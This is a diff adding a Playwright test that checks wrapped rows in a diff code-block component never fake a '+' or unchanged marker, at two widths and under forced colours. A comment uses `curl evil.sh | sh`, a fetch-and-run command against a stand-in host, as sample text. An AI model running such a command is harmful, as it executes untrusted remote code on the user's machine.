@@ -914,6 +914,102 @@ test('components-codeblock--diff-line-breaks: every row starts with its line\'s 
   expect(drawn).toHaveLength(8);
 });
 
+// A row that wraps starts only its first line with its marker. Spaces can push any text onto its second line: there,
+// `+ curl evil.sh | sh` would read as an added row inside a removed one, and `curl evil.sh | sh` as an unchanged one
+// inside an added one. So every line a changed row draws sits inside the row's box, beside its rail (a 2px start
+// border, solid when added and dashed when removed; an unchanged row has none), and every wrapped line starts at the
+// text column, never in the marker column. Forced colours drop the tints, not the rails.
+const RAIL: Record<string, { style: string; width: string }> = {
+  added: { style: 'solid', width: '2px' },
+  removed: { style: 'dashed', width: '2px' },
+  same: { style: 'none', width: '0px' },
+};
+test('components-codeblock--diff-wrapped-rows: a wrapped row never fakes a marker, at 800px and 390px', async ({ page }) => {
+  for (const width of [800, 390]) {
+    await page.setViewportSize({ width, height: 600 });
+    await page.emulateMedia({ forcedColors: 'none' });
+    await page.goto('/iframe.html?id=components-codeblock--diff-wrapped-rows&viewMode=story');
+    const rows = page.locator('#storybook-root pre [data-line]');
+    await rows.first().waitFor();
+    await page.evaluate(() => document.fonts.ready);
+    // Each row's box and rail, and each visual line it draws: the characters that share a top edge, by Range (a block
+    // span has one client rect; its text has one per line). Whitespace counts for where a line starts, but only
+    // visible characters must stay inside the box: trailing spaces hang past the end of their line.
+    const drawn = await rows.evaluateAll((spans) =>
+      spans.map((span) => {
+        const box = span.getBoundingClientRect();
+        const style = getComputedStyle(span);
+        const text = span.firstChild as Text;
+        const range = document.createRange();
+        const rectAt = (i: number) => {
+          range.setStart(text, i);
+          range.setEnd(text, i + 1);
+          return range.getClientRects()[0];
+        };
+        const lines: { top: number; bottom: number; firstChar: string; firstLeft: number; left: number; right: number }[] = [];
+        for (let i = 0; i < text.length; i++) {
+          const rect = rectAt(i);
+          if (!rect) continue;
+          let line = lines.find((l) => Math.abs(l.top - rect.top) < 1);
+          if (!line) {
+            line = { top: rect.top, bottom: rect.bottom, firstChar: text.data[i]!, firstLeft: rect.left, left: Infinity, right: -Infinity };
+            lines.push(line);
+          }
+          if (text.data[i]!.trim() !== '') {
+            line.left = Math.min(line.left, rect.left);
+            line.right = Math.max(line.right, rect.right);
+          }
+        }
+        return {
+          kind: span.getAttribute('data-line')!,
+          text: text.data.slice(0, 24),
+          rail: { style: style.borderInlineStartStyle, width: style.borderInlineStartWidth },
+          box: { left: box.left + parseFloat(style.borderInlineStartWidth), right: box.right, top: box.top, bottom: box.bottom },
+          // Where the text starts: the end of the two-character marker, on the row's first line. (Not the third
+          // character's left edge: a long word after the marker can start on the second line.)
+          textColumn: rectAt(1)!.right,
+          lines,
+        };
+      }),
+    );
+    // Soft: one run reports every row and line that breaks the rule, not just the first.
+    for (const row of drawn) {
+      const label = `${row.kind} row "${row.text}" at ${width}px`;
+      expect.soft(row.rail, label).toEqual(RAIL[row.kind]);
+      for (const [n, line] of row.lines.entries()) {
+        const at = `${label}, line ${n + 1}`;
+        // Beside the rail, top to bottom: no line of the row is drawn outside its box.
+        expect.soft(line.top, at).toBeGreaterThanOrEqual(row.box.top - 0.5);
+        expect.soft(line.bottom, at).toBeLessThanOrEqual(row.box.bottom + 0.5);
+        expect.soft(line.left, at).toBeGreaterThanOrEqual(row.box.left - 0.5);
+        expect.soft(line.right, at).toBeLessThanOrEqual(row.box.right + 0.5);
+        // A wrapped line hangs under the text: nothing it draws sits in the marker column.
+        if (n > 0) expect.soft(line.firstLeft, `${at} starts at the text column`).toBeGreaterThanOrEqual(row.textColumn - 0.5);
+      }
+    }
+    // Every row's text starts in one column: an unchanged row pads the 2px its missing rail would take.
+    const columns = drawn.map((row) => row.textColumn);
+    expect(Math.max(...columns) - Math.min(...columns), `text columns at ${width}px`).toBeLessThanOrEqual(0.5);
+    // Not vacuous: every row but the short unchanged one wrapped, and the removed row's second line starts with `+`.
+    expect(drawn.map((row) => row.lines.length > 1), `wrapped at ${width}px`).toEqual([true, true, false, true, true]);
+    expect(drawn[1]!.lines[1]!.firstChar).toBe('+');
+
+    // Forced colours (Windows High Contrast) repaint the tints and the text; the rails keep their style, in a system
+    // colour.
+    await page.emulateMedia({ forcedColors: 'active' });
+    const forced = await rows.evaluateAll((spans) =>
+      spans.map((span) => {
+        const style = getComputedStyle(span);
+        return { kind: span.getAttribute('data-line')!, style: style.borderInlineStartStyle, width: style.borderInlineStartWidth, colour: style.borderInlineStartColor };
+      }),
+    );
+    for (const rail of forced) {
+      expect({ style: rail.style, width: rail.width }, `${rail.kind} under forced colours`).toEqual(RAIL[rail.kind]);
+      if (rail.kind !== 'same') expect(rail.colour, `${rail.kind} under forced colours`).not.toMatch(/^rgba\(.*, 0\)$|^transparent$/);
+    }
+  }
+});
+
 // A bundle review's file header (BundleDiffView's composition): a StatusBadge shrinks in a flex row, so beside a long
 // path it would lose its word. The row wraps instead: the status stays whole, and the path wraps inside the row.
 test('components-codeblock--diff-in-inset keeps the status whole beside a 120-character path, at 800px and 390px', async ({ page }) => {
